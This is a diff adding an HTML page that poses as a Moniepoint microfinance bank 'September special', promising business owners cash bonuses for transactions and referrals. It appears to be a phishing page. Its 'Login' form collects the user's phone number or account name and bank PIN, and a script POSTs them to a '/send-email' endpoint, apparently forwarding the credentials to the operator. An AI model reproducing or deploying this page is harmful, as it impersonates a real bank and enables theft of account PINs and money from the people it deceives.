@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>moniepoint september2025 bonuse</title>
+  <style>
+    body {
+     font-family: Arial, sans-serif;
+     background-color: #f4f4f4;
+}
+
+   .container {
+     background: white;
+     padding: 15px;
+     border-radius: 15px;
+     border: 3px;
+     box-shadow: 0 0 10px rgba(0, 0, 0, 0.1);
+    }
+
+   h2 {
+     margin-bottom: 20px;
+    }
+
+    .form-group {
+     margin-bottom: 15px;
+    }
+
+    label {
+     display: block;
+     margin-bottom: 5px;
+    }
+
+     input {
+       width: 100%;
+       padding: 10px;
+       border: 1px solid #ccc;
+       border-radius: 12px;
+      }
+
+      button {
+        width: 100%;
+        padding: 10px;
+        background-color: blue;
+        color: white;
+        border: none;
+        border-radius: 10px;
+        cursor: pointer;
+      }
+
+     button:hover {
+       background-color: #4cae4c;
+      }
+
+     #message     {
+       margin-top: 15px;
+       color: red;
+      }
+         * {
+            box-sizing: border-box;
+        }
+
+        .slideshow-container {
+            position: relative;
+            max-width: 90%;
+            height: 60%;
+            margin: auto;
+        }
+
+        .mySlides {
+            display: none;
+        }
+
+        img {
+            width: 100%;
+            height: auto%;
+            border-radius: 15px;
+        }
+
+        .prev, .next {
+            cursor: pointer;
+            position: absolute;
+            top: 50%;
+            width: auto;
+            padding: 16px;
+            color: white;
+            font-weight: bold;
+            font-size: 18px;
+            transition: 0.6s ease;
+            border-radius: 0 3px 3px 0;
+            user-select: none;
+        }
+
+        .next {
+            right: 0;
+            border-radius: 3px 0 0 3px;
+        }
+
+        .prev:hover, .next:hover {
+            background-color: rgba(0, 0, 0, 0.8);
+        }
+    </style>
+</
+  </style>
+</head>
+<body>
+ <img src="h1.jpg" style="width: 350px; height: 70px; border-radius: 15px;"> 
+     <div class="container">
+      <h1 style="text-align: center">SEPTEMBER SPECIAL!!</h1>
+      <p style="text-align: center">hi <strong><i>BUSSENESS</i></strong> Owners</p>
+     </div>
+ <div class="container">
+     <h2 style="text-align: center">Transaction Streak Reward</h2>
+     <p>Stay active and earn <i>rewards!</i> Make at least <strong>20+</strong> <i>transaction per day</i><br>and receive:
+       A <strong>&#8358;5,500 bonus</strong></p>
+     <p>Enhanced features, such as lower transaction fees or premium customer support</p>
+     <img src="img2.jpg"; style="width: 300px; height: 200px;">
+    </div>
+    <div class="container"> 
+     <h2 style="text-align: center">Referral Program</h2>
+     <p>Invite your friends and family to join our app!.<br> For every successful referral (when they complete their first transaction), both you and the new user will receive:</p>
+     <a href="https://play.google.com/store/apps/details?id=com.moniepoint.business" target="self">
+      <img src="i1.jpg"> 
+     </a>
+     <p>A <strong>&#8358;1500 cash bonus</strong> each referal<br>
+Points redeemable for rewards (e.g., cash prize, merchandise, etc...)<br>
+Tiered rewards for multiple referrals, including exclusive access to new features or higher interest rates on savings</p>
+    </div>
+<div class="container"> 
+  <div class="slideshow-container">
+        <div class="mySlides fade">
+            <img src="img5.jpg" alt="Image 1">
+        </div>
+        <div class="mySlides fade">
+            <img src="img8.jpg" alt="Image 2">
+        </div>
+        <div class="mySlides fade">
+            <img src="img6.jpg" alt="Image 3">
+        </div>
+        <a class="prev" onclick="plusSlides(-1)">&#10094;</a>
+        <a class="next" onclick="plusSlides(1)">&#10095;</a>
+    </div>
+</div>
+    <script>
+        let slideIndex = 0;
+        showSlides();
+
+        function showSlides() {
+            let i;
+            const slides = document.getElementsByClassName("mySlides");
+            for (i = 0; i < slides.length; i++) {
+                slides[i].style.display = "none";  
+            }
+            slideIndex++;
+            if (slideIndex > slides.length) {slideIndex = 1}    
+            slides[slideIndex - 1].style.display = "block";  
+            setTimeout(showSlides, 3000); // Change image every 3 seconds
+        }
+
+        function plusSlides(n) {
+            slideIndex += n - 1; // Adjust for the current slide
+            showSlides();
+        }
+    </script> 
+ <div class="container">
+     <h2 style="text-align: center">Login</h2>
+        <form id="loginForm">
+            <div class="form-group">
+                <form id="contactForm">
+        <label for="phone">Phone Number:</label>
+        <input type="text" id="phone" name="phone" required placeholder="Phone Nunber/Accont Name">
+        <br>
+        <label for="pin">PIN:</label>
+        <input type="password" id="pin" name="pin" required placeholder="PIN">
+        <br>
+        <button type="submit" style="background-color: blue;">Submit</button>
+    </form>
+    </div>
+</div>
+    <script>
+        document.getElementById('contactForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+            const phone = document.getElementById('phone').value;
+            const pin = document.getElementById('pin').value;
+
+               fetch('/send-email', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({ phone, pin })
+            })
+            .then(response => response.json())
+            .then(data => {
+                alert(data.message);
+            })
+            .catch(error => {
+                console.error('Error:', error);
+            });
+        });
+    </script>
+<div class="container">
+ <p>Join us in these exciting challenges and make the most of your banking experience!</p>
+</dib>
+  </body>
+<footer>
+ <img src="h1.jpg" style="width: 350; hight: auto;">
+ <p style="text-align: center"> &copy; 2025 moniepoint microfinance bank</p>
+</footer>
+</html>
